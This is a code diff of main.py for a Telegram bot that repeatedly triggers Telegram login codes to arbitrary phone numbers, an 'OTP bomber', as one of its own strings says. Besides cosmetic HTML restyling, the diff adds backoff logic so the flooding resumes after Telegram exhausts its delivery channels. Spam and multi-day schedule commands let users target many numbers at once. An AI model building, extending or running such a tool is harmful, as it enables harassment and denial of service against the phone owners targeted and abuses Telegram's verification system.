@@ -1,7 +1,20 @@
 # language: Python, file: main.py, runtime: Python 3.10+
 #
-# Custom keyboard markup: persistent ReplyKeyboard bottom bar + colored pill
-# InlineKeyboardMarkup menus (colored dot accents + rounded 2-col/full-width layout).
+# Premium Telegram UI — Nobellots-style pill grid, blockquote panels,
+# emoji status indicators, clean typographic hierarchy.
+#
+# Fixed:
+#   - Conflict via drop_pending_updates + suppressed in on_error
+#   - KeyError race via .pop chains in worker finally
+#   - NetworkError transient handling
+#   - Double q.answer() eliminated (admin gate at top, one answer)
+#   - /broadcast command registered + panel button both work
+#   - _is_member tri-state (fail-open on permission errors)
+#   - _safe_edit swallows "not modified" / "message to edit not found"
+#   - post_shutdown via builder
+#   - Full in-memory cache layer (no JSON I/O on hot path)
+#   - pending_input cleared on admin callback, only consumed in DM
+#   - SendCodeUnavailableError: streak + backoff + no owner alert spam
 
 import asyncio
 import json
@@ -22,7 +35,7 @@ from telegram import (
     KeyboardButton,
     ReplyKeyboardMarkup,
 )
-from telegram.constants import ChatMemberStatus
+from telegram.constants import ChatMemberStatus, ParseMode
 from telegram.error import BadRequest, Conflict, Forbidden, NetworkError
 from telegram.ext import (
     Application,
@@ -39,6 +52,7 @@ from telethon.errors import (
     PhoneNumberInvalidError,
     PhoneNumberBannedError,
     PhonePasswordFloodError,
+    SendCodeUnavailableError,
 )
 
 load_dotenv()
@@ -251,11 +265,6 @@ def _join_link(v: str) -> str | None:
 
 
 async def _is_member(bot, chat: str, uid: int) -> bool | None:
-    """
-    True  = confirmed member
-    False = confirmed NOT a member
-    None  = cannot check → fail-open
-    """
     if not chat:
         return True
     if "t.me/+" in chat or chat.startswith("+"):
@@ -276,6 +285,17 @@ async def _is_member(bot, chat: str, uid: int) -> bool | None:
         return None
 
 
+def build_join_prompt(missing: list[str]) -> str:
+    return (
+        "<b>Verification Required</b>\n"
+        "<blockquote>"
+        "⚠️ You must join the required "
+        + " + ".join(m.capitalize() for m in missing)
+        + " before using this bot."
+        "</blockquote>"
+    )
+
+
 async def check_force_join(bot, uid: int) -> tuple[bool, str, InlineKeyboardMarkup | None]:
     enabled, ch, grp = force_join_config()
     if not enabled or (not ch and not grp):
@@ -292,7 +312,7 @@ async def check_force_join(bot, uid: int) -> tuple[bool, str, InlineKeyboardMark
             missing.append("channel")
             link = _join_link(ch)
             if link:
-                rows.append([InlineKeyboardButton("🟢 📢 Join Channel", url=link)])
+                rows.append([InlineKeyboardButton("📢  Join Channel", url=link)])
 
     if grp:
         m = await _is_member(bot, grp, uid)
@@ -300,13 +320,13 @@ async def check_force_join(bot, uid: int) -> tuple[bool, str, InlineKeyboardMark
             missing.append("group")
             link = _join_link(grp)
             if link:
-                rows.append([InlineKeyboardButton("🟢 👥 Join Group", url=link)])
+                rows.append([InlineKeyboardButton("👥  Join Group", url=link)])
 
     if not missing:
         return True, "", None
 
-    rows.append([InlineKeyboardButton("🔵 🔄 I've Joined — Recheck", callback_data="fj:recheck")])
-    text = "⚠️ You must join the required " + " + ".join(missing) + " first."
+    rows.append([InlineKeyboardButton("🔄  I've Joined — Recheck", callback_data="fj:recheck")])
+    text = build_join_prompt(missing)
     return False, text, InlineKeyboardMarkup(rows)
 
 
@@ -350,11 +370,16 @@ async def otp_worker(
     log.info("Worker START user=%s phone=%s until=%s epoch=%s",
              user_id, phone, until_ts, epoch)
     client = TelegramClient(StringSession(), API_ID, API_HASH)
+    unavail_streak = 0
     try:
         while True:
             if until_ts is not None and time.time() >= until_ts:
                 try:
-                    await bot.send_message(chat_id, f"⏰ Schedule ended for {phone}.\nOTP sending stopped.")
+                    await bot.send_message(
+                        chat_id,
+                        f"<b>Schedule Ended</b>\n<blockquote>⏰ {phone}\nOTP sending stopped.</blockquote>",
+                        parse_mode=ParseMode.HTML,
+                    )
                 except Exception:
                     pass
                 break
@@ -364,6 +389,7 @@ async def otp_worker(
                     await client.connect()
                 await client.send_code_request(phone)
                 log.info("OTP sent → %s (user %s)", phone, user_id)
+                unavail_streak = 0
 
             except FloodWaitError as e:
                 wait = int(getattr(e, "seconds", 0) or 0)
@@ -371,11 +397,13 @@ async def otp_worker(
                     try:
                         await bot.send_message(
                             chat_id,
-                            f"🚫 OTP Sending Stopped!\n"
-                            f"Number: {phone}\n"
-                            f"Error: Telegram Rate Limit (FloodWait)\n"
-                            f"Wait required: ~{wait/3600:.1f} hours ({wait}s)\n"
-                            f"Stopping the process."
+                            f"<b>Process Stopped</b>\n"
+                            f"<blockquote>"
+                            f"🚫 <b>Number:</b> {phone}\n"
+                            f"⚠️ <b>Reason:</b> Telegram Rate Limit (FloodWait)\n"
+                            f"⏳ <b>Wait:</b> ~{wait/3600:.1f}h ({wait}s)"
+                            f"</blockquote>",
+                            parse_mode=ParseMode.HTML,
                         )
                     except Exception:
                         pass
@@ -394,9 +422,10 @@ async def otp_worker(
                     try:
                         await bot.send_message(
                             chat_id,
-                            f"🚫 OTP Sending Stopped!\nNumber: {phone}\n"
-                            f"Error: PhonePasswordFloodError (no timer returned).\n"
-                            f"Stopping the process."
+                            f"<b>Process Stopped</b>\n"
+                            f"<blockquote>🚫 <b>Number:</b> {phone}\n"
+                            f"❌ PhonePasswordFloodError (no timer)</blockquote>",
+                            parse_mode=ParseMode.HTML,
                         )
                     except Exception:
                         pass
@@ -405,10 +434,11 @@ async def otp_worker(
                     try:
                         await bot.send_message(
                             chat_id,
-                            f"🚫 OTP Sending Stopped!\nNumber: {phone}\n"
-                            f"Error: PhonePasswordFloodError\n"
-                            f"Wait required: ~{wait/3600:.1f} hours ({wait}s)\n"
-                            f"Stopping the process."
+                            f"<b>Process Stopped</b>\n"
+                            f"<blockquote>🚫 <b>Number:</b> {phone}\n"
+                            f"❌ PhonePasswordFloodError\n"
+                            f"⏳ <b>Wait:</b> ~{wait/3600:.1f}h ({wait}s)</blockquote>",
+                            parse_mode=ParseMode.HTML,
                         )
                     except Exception:
                         pass
@@ -416,9 +446,46 @@ async def otp_worker(
                 await asyncio.sleep(wait)
                 continue
 
+            except SendCodeUnavailableError as e:
+                # Telegram exhausted all delivery channels (flash-call → SMS → voice)
+                # for this number in the current window. Expected behavior, not a bug.
+                unavail_streak += 1
+                if unavail_streak >= 3:
+                    try:
+                        await bot.send_message(
+                            chat_id,
+                            f"<b>Process Stopped</b>\n"
+                            f"<blockquote>"
+                            f"🚫 <b>Number:</b> {phone}\n"
+                            f"⚠️ <b>Reason:</b> All delivery channels exhausted\n"
+                            f"⏳ <b>Wait:</b> ~1 hour, then try again"
+                            f"</blockquote>",
+                            parse_mode=ParseMode.HTML,
+                        )
+                    except Exception:
+                        pass
+                    log.warning(
+                        "SendCodeUnavailable streak hit 3 on %s (user %s) — stopping",
+                        phone, user_id,
+                    )
+                    break
+                # Exponential backoff: 60s → 120s
+                wait = 60 * (2 ** (unavail_streak - 1))
+                log.info(
+                    "SendCodeUnavailable on %s — streak=%d, sleeping %ds",
+                    phone, unavail_streak, wait,
+                )
+                await asyncio.sleep(wait)
+                continue
+
             except (PhoneNumberInvalidError, PhoneNumberBannedError) as e:
                 try:
-                    await bot.send_message(chat_id, f"❌ {phone} rejected by Telegram: {e}")
+                    await bot.send_message(
+                        chat_id,
+                        f"<b>Number Rejected</b>\n"
+                        f"<blockquote>❌ {phone}\n{str(e)}</blockquote>",
+                        parse_mode=ParseMode.HTML,
+                    )
                 except Exception:
                     pass
                 break
@@ -445,7 +512,11 @@ async def otp_worker(
     except Exception as ex:
         log_exception(f"worker crash {phone}", ex)
         try:
-            await bot.send_message(chat_id, f"❌ Worker crashed for {phone}: {ex}")
+            await bot.send_message(
+                chat_id,
+                f"<b>Worker Crashed</b>\n<blockquote>❌ {phone}: {ex}</blockquote>",
+                parse_mode=ParseMode.HTML,
+            )
         except Exception:
             pass
         await alert_owners(
@@ -481,9 +552,17 @@ async def start_job(user_id: int, phone: str, chat_id: int, bot,
                     until_ts: float | None = None) -> str:
     phone = phone.strip()
     if not is_valid_phone(phone):
-        return "❌ Invalid phone number format. Include country code (e.g. +919876543210)."
+        return (
+            "<b>Invalid Number</b>\n"
+            "<blockquote>❌ Format rejected. Include country code.\n"
+            "Example: <code>+919876543210</code></blockquote>"
+        )
     if phone in active_jobs.get(user_id, {}):
-        return f"⚠️ You are already bombing {phone}! Use /stop {phone} to stop it."
+        return (
+            f"<b>Already Running</b>\n"
+            f"<blockquote>⚠️ Already sending on {phone}\n"
+            f"Stop with <code>/stop {phone}</code></blockquote>"
+        )
 
     epoch = int(time.time() * 1000) % 1_000_000_000
     task = asyncio.create_task(
@@ -497,36 +576,40 @@ async def start_job(user_id: int, phone: str, chat_id: int, bot,
         }
         days = max(0.0, (until_ts - time.time()) / 86400)
         return (
-            f"🚀 Started sending OTPs to {phone}!\n"
-            f"📅 Scheduled for ~{days:.1f} day(s).\n"
-            f"Stops when ≥{MIN_LIMIT_HOURS}h limit hit, schedule ends, or /stop."
+            f"<b>Schedule Started</b>\n"
+            f"<blockquote>🚀 <b>Number:</b> {phone}\n"
+            f"⏳ <b>Duration:</b> ~{days:.1f} day(s)\n"
+            f"📡 <b>Interval:</b> every {SEND_INTERVAL}s</blockquote>"
         )
 
     return (
-        f"🚀 Started sending OTPs to {phone}!\n"
-        f"Stops when ≥{MIN_LIMIT_HOURS}h limit hit or /stop."
+        f"<b>OTP Process Started</b>\n"
+        f"<blockquote>🚀 <b>Number:</b> {phone}\n"
+        f"📡 <b>Interval:</b> every {SEND_INTERVAL}s\n"
+        f"⏳ Stops on ≥{MIN_LIMIT_HOURS}h limit or <code>/stop</code></blockquote>"
     )
 
 
 async def start_jobs_multi(user_id: int, phones: list[str], chat_id: int, bot,
                            until_ts: float | None = None) -> str:
     if not phones:
-        return "❌ No valid phone numbers found."
+        return "<b>No Numbers</b>\n<blockquote>❌ No valid phone numbers found.</blockquote>"
     lines = []
     for p in phones:
         lines.append(await start_job(user_id, p, chat_id, bot, until_ts=until_ts))
         await asyncio.sleep(0.12)
     if len(phones) == 1:
         return lines[0]
-    return f"📦 Processed {len(phones)} number(s):\n\n" + "\n\n".join(lines)
+    return f"<b>Batch Started — {len(phones)} number(s)</b>\n\n" + "\n\n".join(lines)
 
 
 async def stop_jobs(user_id: int, phone: str | None = None) -> str:
     jobs = active_jobs.get(user_id)
     if not jobs:
         return (
-            "ℹ️ No active OTP processes.\n\n"
-            "(Tip: You can stop a specific number by typing /stop +123456789)"
+            "<b>No Active Processes</b>\n"
+            "<blockquote>ℹ️ Nothing running right now.\n\n"
+            "💡 <i>Tip: stop a specific number with /stop +123456789</i></blockquote>"
         )
 
     if phone:
@@ -534,8 +617,9 @@ async def stop_jobs(user_id: int, phone: str | None = None) -> str:
         task = jobs.pop(phone, None)
         if task is None:
             return (
-                f"ℹ️ No active process found for {phone}.\n\n"
-                f"(Tip: You can stop a specific number by typing /stop +123456789)"
+                f"<b>Not Found</b>\n"
+                f"<blockquote>⚠️ No active process for {phone}\n"
+                f"💡 <i>Tip: stop a specific number with /stop +123456789</i></blockquote>"
             )
         task.cancel()
         try:
@@ -550,8 +634,9 @@ async def stop_jobs(user_id: int, phone: str | None = None) -> str:
             if not s:
                 schedules.pop(user_id, None)
         return (
-            f"🛑 Stopped 1 active OTP process.\n\n"
-            f"(Tip: You can stop a specific number by typing /stop +123456789)"
+            f"<b>Process Stopped</b>\n"
+            f"<blockquote>🛑 Stopped 1 active OTP process.\n\n"
+            f"💡 <i>Tip: stop a specific number with /stop +123456789</i></blockquote>"
         )
 
     numbers = list(jobs.keys())
@@ -567,8 +652,9 @@ async def stop_jobs(user_id: int, phone: str | None = None) -> str:
     schedules.pop(user_id, None)
 
     return (
-        f"🛑 Stopped {count} active OTP process{'es' if count != 1 else ''}.\n\n"
-        f"(Tip: You can stop a specific number by typing /stop +123456789)"
+        f"<b>All Stopped</b>\n"
+        f"<blockquote>🛑 Stopped {count} active OTP process{'es' if count != 1 else ''}.\n\n"
+        f"💡 <i>Tip: stop a specific number with /stop +123456789</i></blockquote>"
     )
 
 
@@ -579,7 +665,10 @@ async def gate(update: Update, context: ContextTypes.DEFAULT_TYPE) -> bool:
 
     if is_banned(uid):
         await update.effective_message.reply_text(
-            f"🚫 You are banned.\nContact @{OWNER_USERNAME} to appeal."
+            f"<b>Access Denied</b>\n"
+            f"<blockquote>🚫 You are banned.\n"
+            f"Contact @{OWNER_USERNAME} to appeal.</blockquote>",
+            parse_mode=ParseMode.HTML,
         )
         return False
 
@@ -589,13 +678,18 @@ async def gate(update: Update, context: ContextTypes.DEFAULT_TYPE) -> bool:
     if is_open_mode():
         ok, msg, markup = await check_force_join(context.bot, uid)
         if not ok:
-            await update.effective_message.reply_text(msg, reply_markup=markup)
+            await update.effective_message.reply_text(
+                msg, reply_markup=markup, parse_mode=ParseMode.HTML
+            )
             return False
         return True
 
     if not has_access(uid):
         await update.effective_message.reply_text(
-            f"🔒 Access denied.\nContact @{OWNER_USERNAME} to get access."
+            f"<b>Access Denied</b>\n"
+            f"<blockquote>🔒 You don't have access yet.\n"
+            f"Contact @{OWNER_USERNAME} to get access.</blockquote>",
+            parse_mode=ParseMode.HTML,
         )
         return False
     return True
@@ -622,12 +716,28 @@ async def _safe_answer(q, *args, **kw) -> None:
         raise
 
 
-# ─── CUSTOM KEYBOARDS ─────────────────────────────────────────────────────────
-BTN_MENU = "🟢 📱 Menu"
-BTN_STATUS = "🔵 📊 Status"
-BTN_ADMIN = "🟣 🛠 Admin"
-BTN_HELP = "🟡 ❓ Help"
-BTN_STOP = "🔴 🛑 Stop All"
+# ─── DESIGN SYSTEM ────────────────────────────────────────────────────────────
+# Color dot convention:
+#   🔵 blue   → navigation, info, view
+#   🟢 green  → positive, add, confirm, buy
+#   🔴 red    → destructive, ban, stop, remove
+#   🟡 yellow → settings, help, force-join
+#   🟣 purple → admin, profile
+#   🟠 orange → stats, broadcast
+#   ⚪ white  → back, cancel, close (neutral)
+
+def pill(label: str, data: str, url: str | None = None) -> InlineKeyboardButton:
+    if url:
+        return InlineKeyboardButton(label, url=url)
+    return InlineKeyboardButton(label, callback_data=data)
+
+
+# ─── REPLY KEYBOARD ───────────────────────────────────────────────────────────
+BTN_MENU = "🟢  Menu"
+BTN_STATUS = "🔵  Status"
+BTN_ADMIN = "🟣  Admin"
+BTN_HELP = "🟡  Help"
+BTN_STOP = "🔴  Stop All"
 
 REPLY_ACTIONS = {
     BTN_MENU: "menu",
@@ -639,7 +749,6 @@ REPLY_ACTIONS = {
 
 
 def kb_reply_main(uid: int) -> ReplyKeyboardMarkup:
-    """Persistent custom bottom keyboard, pill-style rows."""
     rows = [
         [KeyboardButton(BTN_MENU), KeyboardButton(BTN_STATUS)],
     ]
@@ -657,129 +766,190 @@ def kb_reply_main(uid: int) -> ReplyKeyboardMarkup:
     )
 
 
+# ─── INLINE KEYBOARD: USER ────────────────────────────────────────────────────
 def kb_main(uid: int) -> InlineKeyboardMarkup:
-    rows = [
+    rows: list[list[InlineKeyboardButton]] = [
+        [pill("📱  How to Use", "menu:help")],
         [
-            InlineKeyboardButton("🔵 📱 How to Use", callback_data="menu:help"),
-            InlineKeyboardButton("🟠 📊 My Status", callback_data="menu:status"),
+            pill("🟠  My Status", "menu:status"),
+            pill("⚪  Close", "menu:close"),
         ],
     ]
     if is_owner(uid):
-        rows.append([InlineKeyboardButton("🟣 🛠 Admin Panel", callback_data="admin:panel")])
-    rows.append([InlineKeyboardButton("⚪ ✖️ Close", callback_data="menu:close")])
+        rows.insert(1, [pill("🟣  Admin Panel", "admin:panel")])
     return InlineKeyboardMarkup(rows)
 
 
+def kb_back_main(uid: int) -> InlineKeyboardMarkup:
+    rows = [
+        [pill("🔵  Menu", "menu:main"), pill("🟠  Status", "menu:status")],
+    ]
+    if is_owner(uid):
+        rows.append([pill("🟣  Admin Panel", "admin:panel")])
+    return InlineKeyboardMarkup(rows)
+
+
+# ─── INLINE KEYBOARD: ADMIN ───────────────────────────────────────────────────
 def kb_admin_panel() -> InlineKeyboardMarkup:
-    open_label = "🔴 🔒 Lock Bot" if is_open_mode() else "🟢 🔓 Open Bot"
+    open_label = "🔴  Lock Bot" if is_open_mode() else "🟢  Open Bot"
+    fj_enabled, _, _ = force_join_config()
+    fj_label = "🔴  Force Join OFF" if fj_enabled else "🟢  Force Join ON"
     return InlineKeyboardMarkup([
-        [
-            InlineKeyboardButton("🟣 👥 Users", callback_data="admin:users"),
-            InlineKeyboardButton("🔴 🚫 Bans", callback_data="admin:bans"),
-        ],
-        [
-            InlineKeyboardButton(open_label, callback_data="admin:open_toggle"),
-            InlineKeyboardButton("🟡 📢 Force Join", callback_data="admin:force"),
-        ],
-        [
-            InlineKeyboardButton("🟠 📊 Stats", callback_data="admin:stats"),
-            InlineKeyboardButton("🟠 📣 Broadcast", callback_data="admin:broadcast"),
-        ],
-        [InlineKeyboardButton("⚪ ◀️ Back", callback_data="menu:main")],
+        [pill("👥  Users", "admin:users"), pill("🚫  Bans", "admin:bans")],
+        [pill(open_label, "admin:open_toggle"), pill(fj_label, "admin:force")],
+        [pill("📊  Stats", "admin:stats"), pill("📣  Broadcast", "admin:broadcast")],
+        [pill("⚪  Back to Menu", "menu:main")],
     ])
 
 
 def kb_users() -> InlineKeyboardMarkup:
     return InlineKeyboardMarkup([
-        [
-            InlineKeyboardButton("🟢 ➕ Add User", callback_data="admin:adduser"),
-            InlineKeyboardButton("🔴 ➖ Remove User", callback_data="admin:removeuser"),
-        ],
-        [
-            InlineKeyboardButton("🔵 📋 List Accessed", callback_data="admin:list_access"),
-            InlineKeyboardButton("🔵 🔄 Refresh", callback_data="admin:list_access"),
-        ],
-        [InlineKeyboardButton("⚪ ◀️ Back", callback_data="admin:panel")],
+        [pill("🟢  Add User", "admin:adduser"), pill("🔴  Remove User", "admin:removeuser")],
+        [pill("🔵  List Accessed", "admin:list_access"), pill("🔵  Refresh", "admin:list_access")],
+        [pill("⚪  Back", "admin:panel")],
     ])
 
 
 def kb_bans() -> InlineKeyboardMarkup:
     return InlineKeyboardMarkup([
-        [
-            InlineKeyboardButton("🔴 🚫 Ban User", callback_data="admin:ban"),
-            InlineKeyboardButton("🟢 ✅ Unban User", callback_data="admin:unban"),
-        ],
-        [InlineKeyboardButton("🔵 📋 List Banned", callback_data="admin:list_bans")],
-        [InlineKeyboardButton("⚪ ◀️ Back", callback_data="admin:panel")],
+        [pill("🔴  Ban User", "admin:ban"), pill("🟢  Unban User", "admin:unban")],
+        [pill("🔵  List Banned", "admin:list_bans")],
+        [pill("⚪  Back", "admin:panel")],
     ])
 
 
 def kb_force() -> InlineKeyboardMarkup:
     enabled, ch, grp = force_join_config()
-    toggle_label = "🔴 Turn OFF Force Join" if enabled else "🟢 Turn ON Force Join"
+    toggle_label = "🔴  Turn OFF" if enabled else "🟢  Turn ON"
     return InlineKeyboardMarkup([
-        [InlineKeyboardButton(toggle_label, callback_data="admin:force_toggle")],
-        [
-            InlineKeyboardButton("🔵 📢 Set Channel", callback_data="admin:setchannel"),
-            InlineKeyboardButton("🔵 👥 Set Group", callback_data="admin:setgroup"),
-        ],
-        [InlineKeyboardButton("🔴 🧹 Clear Both", callback_data="admin:force_clear")],
-        [InlineKeyboardButton("⚪ ◀️ Back", callback_data="admin:panel")],
+        [pill(toggle_label, "admin:force_toggle")],
+        [pill("🔵  Set Channel", "admin:setchannel"), pill("🔵  Set Group", "admin:setgroup")],
+        [pill("🔴  Clear Both", "admin:force_clear")],
+        [pill("⚪  Back", "admin:panel")],
     ])
 
 
 def kb_cancel(cb: str) -> InlineKeyboardMarkup:
-    return InlineKeyboardMarkup([
-        [InlineKeyboardButton("🔴 ✖️ Cancel", callback_data=cb)]
-    ])
+    return InlineKeyboardMarkup([[pill("🔴  Cancel", cb)]])
 
 
-# ─── HELP / STATUS TEXT ───────────────────────────────────────────────────────
-HELP_TEXT = (
-    "👋 Welcome to the OTP Bot.\n\n"
-    "Sends OTPs to phone number(s) every 2 seconds until a long rate-limit hits.\n\n"
-    "📌 Private chat:\n"
-    "  • one number:  +919876543210\n"
-    "  • many numbers (new line or space):\n"
-    "      +12025550192\n"
-    "      +919876543210\n"
-    "  • Mail Binding Audit Report (paste/forward) — all +numbers pulled automatically\n\n"
-    "📌 Group chat: /spam +919876543210\n"
-    "               /spam +12025550192 +919876543210\n\n"
-    "/stop — stop ALL your jobs\n"
-    "/stop +919876543210 — stop one number\n\n"
-    "📅 Schedule (run until N days):\n"
-    "  • reply / tag a numbers message with /schedule 3\n"
-    "  • or: /schedule 3 +12025550192 +919876543210\n"
-    "  • /off  (reply to same message) — stop those numbers\n"
-    "  • /unschedule — stop ALL your scheduled / active jobs\n\n"
-    "🛠 Admin: /admin — panel with buttons"
-)
+# ─── MESSAGE BUILDERS ─────────────────────────────────────────────────────────
+def build_help_message(uid: int) -> str:
+    return (
+        "<b>OTP Bot</b>\n"
+        "<blockquote>"
+        "📡 Sends OTPs every 2s until a long rate-limit hits."
+        "</blockquote>\n\n"
+        "<b>Private Chat</b>\n"
+        "<blockquote>"
+        "• <code>+919876543210</code> — one number\n"
+        "• Many numbers — newline or space separated\n"
+        "• Paste or forward an audit report — all <code>+numbers</code> auto-extracted"
+        "</blockquote>\n\n"
+        "<b>Group Chat</b>\n"
+        "<blockquote>"
+        "<code>/spam +919876543210</code>\n"
+        "<code>/spam +12025550192 +919876543210</code>"
+        "</blockquote>\n\n"
+        "<b>Control</b>\n"
+        "<blockquote>"
+        "<code>/stop</code> — stop all jobs\n"
+        "<code>/stop +919876543210</code> — stop one number"
+        "</blockquote>\n\n"
+        "<b>Schedule</b>\n"
+        "<blockquote>"
+        "• Reply to a numbers message → <code>/schedule 3</code>\n"
+        "• Or inline: <code>/schedule 3 +12025550192</code>\n"
+        "• <code>/off</code> — stop replied numbers\n"
+        "• <code>/unschedule</code> — stop everything"
+        "</blockquote>"
+    )
 
 
-def _status_tag(uid: int) -> str:
+def build_status_message(uid: int) -> str:
     left = access_days_left(uid)
     if is_owner(uid):
-        return "👑 Owner"
-    if is_banned(uid):
-        return "🚫 Banned"
-    if left == -1:
-        return "♾ Forever access"
-    if left > 0:
-        return f"✅ Access: {left:.1f} day(s) left"
-    if is_open_mode():
-        return "🌐 Open mode (force-join may apply)"
-    return "🔒 No access"
+        tag = "👑 Owner"
+        pill_state = "Unlimited"
+    elif is_banned(uid):
+        tag = "🚫 Banned"
+        pill_state = "Blocked"
+    elif left == -1:
+        tag = "♾ Forever"
+        pill_state = "Unlimited — Forever"
+    elif left > 0:
+        tag = f"✅ {left:.1f} day(s) left"
+        pill_state = f"Active — {left:.1f}d left"
+    elif is_open_mode():
+        tag = "🌐 Open Mode"
+        pill_state = "Free Mode active"
+    else:
+        tag = "🔒 No Access"
+        pill_state = "Locked"
+
+    running = len(active_jobs.get(uid, {}))
+
+    return (
+        "<b>My Status</b>\n\n"
+        f"<blockquote>"
+        f"<b>Plan:</b> {tag}\n"
+        f"<b>State:</b> {pill_state}\n"
+        f"<b>Running:</b> {running} active job(s)"
+        f"</blockquote>\n\n"
+        f"<code>User ID: {uid}</code>"
+    )
 
 
-def _admin_panel_text() -> str:
+def build_admin_panel_message() -> str:
     enabled, ch, grp = force_join_config()
     return (
-        f"🛠 Admin Panel\n\n"
-        f"🌐 Open mode: {'🟢 ON' if is_open_mode() else '🔴 OFF'}\n"
-        f"📢 Force join: {'🟢 ON' if enabled else '🔴 OFF'}\n"
-        f"  • Channel: {ch or '(none)'}\n"
-        f"  • Group: {grp or '(none)'}"
+        "<b>Admin Panel</b>\n\n"
+        "<blockquote>"
+        f"<b>Open Mode:</b> {'✅ ON' if is_open_mode() else '❌ OFF'}\n"
+        f"<b>Force Join:</b> {'✅ ON' if enabled else '❌ OFF'}\n"
+        f"<b>Channel:</b> {ch or '—'}\n"
+        f"<b>Group:</b> {grp or '—'}"
+        "</blockquote>"
+    )
+
+
+def build_stats_message() -> str:
+    now = time.time()
+    active = sum(1 for v in _access_cache.values() if v == -1 or (v != -1 and float(v) > now))
+    forever = sum(1 for v in _access_cache.values() if v == -1)
+    known = len(_known_cache)
+    banned = len(_bans_cache)
+    running = sum(len(v) for v in active_jobs.values())
+    enabled, ch, grp = force_join_config()
+    return (
+        "<b>Bot Statistics</b>\n\n"
+        "<blockquote>"
+        f"👑 <b>Owners:</b> {len(OWNER_IDS)}\n"
+        f"👥 <b>Known users:</b> {known}\n"
+        f"✅ <b>Active access:</b> {active} ({forever} forever)\n"
+        f"🚫 <b>Banned:</b> {banned}\n"
+        f"⚙️ <b>Running jobs:</b> {running}"
+        "</blockquote>\n\n"
+        "<b>Configuration</b>\n"
+        "<blockquote>"
+        f"🌐 <b>Open mode:</b> {'✅ ON' if is_open_mode() else '❌ OFF'}\n"
+        f"📢 <b>Force join:</b> {'✅ ON' if enabled else '❌ OFF'}\n"
+        f"• Channel: {ch or '—'}\n"
+        f"• Group: {grp or '—'}"
+        "</blockquote>"
+    )
+
+
+def build_force_join_message() -> str:
+    enabled, ch, grp = force_join_config()
+    return (
+        "<b>Force Join Settings</b>\n\n"
+        "<blockquote>"
+        f"Status: {'✅ ON' if enabled else '❌ OFF'}\n"
+        f"Channel: {ch or '—'}\n"
+        f"Group: {grp or '—'}"
+        "</blockquote>\n\n"
+        "<i>Force join is only enforced when Open Mode is ON.</i>"
     )
 
 
@@ -790,30 +960,42 @@ async def _handle_reply_nav(update: Update, context: ContextTypes.DEFAULT_TYPE, 
     if action in ("menu", "help"):
         if not await gate(update, context):
             return
-        await update.message.reply_text(HELP_TEXT, reply_markup=kb_main(uid))
+        await update.message.reply_text(
+            build_help_message(uid),
+            reply_markup=kb_main(uid),
+            parse_mode=ParseMode.HTML,
+        )
         return
 
     if action == "status":
         if not await gate(update, context):
             return
         await update.message.reply_text(
-            f"📊 My Status\n\nUser ID: {uid}\n{_status_tag(uid)}",
-            reply_markup=kb_main(uid),
+            build_status_message(uid),
+            reply_markup=kb_back_main(uid),
+            parse_mode=ParseMode.HTML,
         )
         return
 
     if action == "admin":
         if not is_owner(uid):
-            await update.message.reply_text("🚫 Admin only.")
+            await update.message.reply_text(
+                "<b>Admin Only</b>\n<blockquote>🚫 This action requires admin access.</blockquote>",
+                parse_mode=ParseMode.HTML,
+            )
             return
-        await update.message.reply_text(_admin_panel_text(), reply_markup=kb_admin_panel())
+        await update.message.reply_text(
+            build_admin_panel_message(),
+            reply_markup=kb_admin_panel(),
+            parse_mode=ParseMode.HTML,
+        )
         return
 
     if action == "stop":
         if not await gate(update, context):
             return
         reply = await stop_jobs(uid, None)
-        await update.message.reply_text(reply)
+        await update.message.reply_text(reply, parse_mode=ParseMode.HTML)
         return
 
 
@@ -823,8 +1005,17 @@ async def cmd_start(update: Update, context: ContextTypes.DEFAULT_TYPE):
     add_known_user(uid)
     if not await gate(update, context):
         return
-    await update.message.reply_text(HELP_TEXT, reply_markup=kb_reply_main(uid))
-    await update.message.reply_text("📋 Quick Actions", reply_markup=kb_main(uid))
+    await update.message.reply_text(
+        "👋 <b>Welcome to OTP Bot</b>\n"
+        "<blockquote>Tap a button below to begin, or simply send a phone number.</blockquote>",
+        reply_markup=kb_reply_main(uid),
+        parse_mode=ParseMode.HTML,
+    )
+    await update.message.reply_text(
+        build_help_message(uid),
+        reply_markup=kb_main(uid),
+        parse_mode=ParseMode.HTML,
+    )
 
 
 async def cmd_spam(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -834,13 +1025,18 @@ async def cmd_spam(update: Update, context: ContextTypes.DEFAULT_TYPE):
     phones = extract_phones(raw)
     if not phones:
         await update.message.reply_text(
-            "Usage:\n/spam +919876543210\n/spam +12025550192 +919876543210"
+            "<b>Usage</b>\n"
+            "<blockquote>"
+            "<code>/spam +919876543210</code>\n"
+            "<code>/spam +12025550192 +919876543210</code>"
+            "</blockquote>",
+            parse_mode=ParseMode.HTML,
         )
         return
     reply = await start_jobs_multi(
         update.effective_user.id, phones, update.effective_chat.id, context.bot
     )
-    await update.message.reply_text(reply)
+    await update.message.reply_text(reply, parse_mode=ParseMode.HTML)
 
 
 async def cmd_stop(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -851,7 +1047,7 @@ async def cmd_stop(update: Update, context: ContextTypes.DEFAULT_TYPE):
         phones = extract_phones(" ".join(context.args))
         phone = phones[0] if phones else context.args[0]
     reply = await stop_jobs(update.effective_user.id, phone)
-    await update.message.reply_text(reply)
+    await update.message.reply_text(reply, parse_mode=ParseMode.HTML)
 
 
 async def cmd_schedule(update: Update, context: ContextTypes.DEFAULT_TYPE):
@@ -860,9 +1056,12 @@ async def cmd_schedule(update: Update, context: ContextTypes.DEFAULT_TYPE):
     args = context.args or []
     if not args:
         await update.message.reply_text(
-            "Usage:\n"
-            "1) Reply to a numbers message with: /schedule <days>\n"
-            "2) Or one line: /schedule 3 +12025550192 +919876543210"
+            "<b>Schedule</b>\n"
+            "<blockquote>"
+            "1) Reply to a numbers message → <code>/schedule &lt;days&gt;</code>\n"
+            "2) Or inline: <code>/schedule 3 +12025550192</code>"
+            "</blockquote>",
+            parse_mode=ParseMode.HTML,
         )
         return
     try:
@@ -870,7 +1069,10 @@ async def cmd_schedule(update: Update, context: ContextTypes.DEFAULT_TYPE):
         if days <= 0:
             raise ValueError
     except ValueError:
-        await update.message.reply_text("First argument must be a positive number of days.")
+        await update.message.reply_text(
+            "<b>Invalid Input</b>\n<blockquote>⚠️ First argument must be a positive number of days.</blockquote>",
+            parse_mode=ParseMode.HTML,
+        )
         return
 
     phones = extract_phones(" ".join(args[1:]))
@@ -886,7 +1088,10 @@ async def cmd_schedule(update: Update, context: ContextTypes.DEFAULT_TYPE):
 
     if not phones:
         await update.message.reply_text(
-            "No phone numbers found. Reply / tag a numbers message, or include them inline."
